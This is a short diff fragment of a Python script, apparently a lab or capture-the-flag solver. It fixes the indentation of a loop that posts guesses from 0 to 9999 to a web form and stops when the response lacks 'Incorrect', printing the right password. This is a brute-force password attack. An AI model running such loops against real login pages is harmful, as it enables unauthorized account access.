@@ -11,7 +11,7 @@ for i in range(0, 9999):
 
     temp = s.post(url, data = dat)
 
-  if(temp.text.find('Incorrect' ) == -1):
+    if(temp.text.find('Incorrect' ) == -1):
         print('Right pw is %d' % i)
         print(temp.text)
         break
